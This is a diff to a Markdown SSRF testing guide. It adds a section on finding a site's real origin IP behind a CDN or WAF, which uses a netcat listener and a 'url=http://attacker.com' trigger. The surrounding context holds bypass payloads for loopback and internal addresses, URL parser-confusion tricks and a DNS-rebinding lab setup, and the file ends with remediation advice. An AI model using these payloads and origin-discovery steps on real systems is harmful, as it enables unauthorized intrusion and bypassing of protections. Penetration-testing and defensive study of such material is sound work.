@@ -72,9 +72,9 @@ Before crafting payloads, determine how the input is used server-side:
 3. **Protocol Support:** Does the fetching library support more than `http(s)://`? (e.g., `file://`, `gopher://`, `dict://`, `ftp://`)
 4. **Network Position:** Is the app on-prem (target internal RFC1918 ranges) or cloud-hosted (target the cloud metadata IP)?
 5. **Execution Mode:**
-    - **In-band:** Response of the forged request (or part of it) is shown to the attacker.
-    - **Blind:** No content returned; detect via timing or external interaction.
-    - **Out-of-Band (OOB):** Only confirmable via an external listener receiving the forged request.
+   - **In-band:** Response of the forged request (or part of it) is shown to the attacker.
+   - **Blind:** No content returned; detect via timing or external interaction.
+   - **Out-of-Band (OOB):** Only confirmable via an external listener receiving the forged request.
 
 ## 🧪 6. Testing Methodologies
 
@@ -196,7 +196,24 @@ The simplest first check for blind SSRF — confirm the server actually makes ou
 3. A connection on the listener confirms the server-side request is real
 ```
 
-## 🛡️ 7. Filter Evasion & Encoding Bypass
+## 🎯 7. Origin IP Disclosure Behind a CDN/WAF
+
+If the target site sits behind a CDN or WAF (e.g., Cloudflare), SSRF can be used to make the **server itself** reach out and reveal its real **origin IP**, bypassing the CDN entirely:
+
+- Any SSRF that lets you fetch a URL you fully control (an attacker-owned domain/listener) causes the **origin server** — not the CDN edge node — to make the outbound connection.
+- Logging the source IP of that inbound connection on your own listener reveals the real origin IP, since the request never passes back through the CDN.
+
+```
+1. On attacker-controlled host: nc -lvnp 2121   (or run a simple HTTP listener)
+2. Trigger the vulnerable parameter: url=http://attacker.com:2121/
+3. Check the listener logs — the source IP of the connection is the application's real origin IP, not a CDN edge IP
+```
+
+This is especially effective with **webhooks, "import from URL", PDF generators, and avatar/image-from-URL features**, since those typically run on the actual application server rather than at the CDN edge.
+
+Once the origin IP is known, the CDN/WAF can potentially be bypassed entirely for further testing (e.g., connecting directly to the origin IP with the `Host` header set to the target domain), so this issue is often chained with other findings rather than reported in isolation.
+
+## 🛡️ 8. Filter Evasion & Encoding Bypass
 
 When the host/IP is validated by a naive blocklist or regex:
 
@@ -207,7 +224,7 @@ When the host/IP is validated by a naive blocklist or regex:
 - **URL Parser Confusion:** Exploit differences between how the validation code and the actual HTTP client parse the URL (userinfo `@`, backslashes, fragment `#`, double slashes) so each sees a different host.
 - **Case/Whitespace Tricks:** `Http://`, trailing dots (`http://169.254.169.254./`), or embedded whitespace/control characters against loosely written regex.
 
-### 7.1 Extended Bypass Payload Bank (Loopback / Internal Address Obfuscation)
+### 8.1 Extended Bypass Payload Bank (Loopback / Internal Address Obfuscation)
 
 ```
 http://[::]:5001
@@ -228,7 +245,7 @@ http://localh.st:5001          --> same idea
 http://sub.target.com.127.0.0.1.nip.io:5001   --> wildcard DNS service embedding the target IP in the hostname
 ```
 
-### 7.2 Authority / Userinfo Parser Confusion
+### 8.2 Authority / Userinfo Parser Confusion
 
 Different URL parsers (validation code vs. the actual HTTP client) can disagree on what the "host" is when a URL contains userinfo (`user:pass@`) or multiple `@`/`#` characters:
 
@@ -239,7 +256,7 @@ http://app1.target.com@localhost:5555       --> validator sees "app1.target.com"
 http://app1.target.com@attacker.com         --> same trick redirecting the real connection to attacker.com
 ```
 
-### 7.3 DNS Rebinding Lab Setup (for authorized local testing)
+### 8.3 DNS Rebinding Lab Setup (for authorized local testing)
 
 A minimal way to build your own DNS-rebinding test environment using `bind9`, to validate whether an app re-resolves and re-checks the host at request time (not just at validation time):
 
@@ -256,18 +273,18 @@ systemctl restart bind9
 
 Point a subdomain you control at this zone, then alternate the DNS record's TTL/answer between an allowed external IP and an internal IP between the validation request and the actual fetch, to catch TOCTOU (time-of-check-to-time-of-use) gaps in host validation.
 
-## ✅ 8. Confirmation & Classification Matrix
+## ✅ 9. Confirmation & Classification Matrix
 
-|Result Type|Description|Verification Criterion|
+| Result Type | Description | Verification Criterion |
 |---|---|---|
-|**Direct (In-band)**|Forged request's response body or headers returned to attacker|Internal content reflected (e.g., metadata JSON, internal page HTML)|
-|**Semi-Blind**|Differentiated behavior without full response|Distinct status codes / error messages / response length for open vs closed targets|
-|**Indirect (Blind)**|No content, but behavior changes|Measurable timing delay or app state change correlating with reachability|
-|**Out-of-Band (OOB)**|Interaction logged on external listener|HTTP request or DNS query received on collaborator/listener|
+| **Direct (In-band)** | Forged request's response body or headers returned to attacker | Internal content reflected (e.g., metadata JSON, internal page HTML) |
+| **Semi-Blind** | Differentiated behavior without full response | Distinct status codes / error messages / response length for open vs closed targets |
+| **Indirect (Blind)** | No content, but behavior changes | Measurable timing delay or app state change correlating with reachability |
+| **Out-of-Band (OOB)** | Interaction logged on external listener | HTTP request or DNS query received on collaborator/listener |
 
 _Note: Always capture a baseline request (to a known-good external URL and a known-bad/unreachable one) to calibrate timing and response differences before testing._
 
-## ⚒️ 9. Analysis Tools & Payload Repositories
+## ⚒️ 10. Analysis Tools & Payload Repositories
 
 - **Burp Suite:** Manual testing, Collaborator for OOB/blind detection, match-and-replace for automated host rewriting.
 - **SSRFmap:** Automated SSRF exploitation tool chaining common gadgets (Redis, FastCGI, etc.).
@@ -275,7 +292,7 @@ _Note: Always capture a baseline request (to a known-good external URL and a kno
 - **interactsh / webhook.site:** OOB interaction listeners for blind SSRF confirmation.
 - **Payload Resources:** [PayloadsAllTheThings - SSRF](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery)
 
-## 🛡️ 10. Prevention & Remediation
+## 🛡️ 11. Prevention & Remediation
 
 - ❌ **Avoid Raw User-Supplied URLs:** Never pass a fully attacker-controlled URL directly into a server-side fetch call.
 - ✅ **Strict Allowlisting:** Validate destination host against an allowlist of known-good domains/IPs, resolved and re-checked at request time (not just at validation time).
@@ -284,4 +301,3 @@ _Note: Always capture a baseline request (to a known-good external URL and a kno
 - ✅ **Disable Redirect Following:** Or re-validate the destination host after every redirect hop.
 - ✅ **Network Segmentation:** Run the fetching service with no route to sensitive internal services or cloud metadata endpoints (e.g., enforce IMDSv2 on AWS, use metadata firewalling).
 - ✅ **Principle of Least Privilege:** Minimize what the fetching service's credentials/role can access if SSRF is exploited.
-
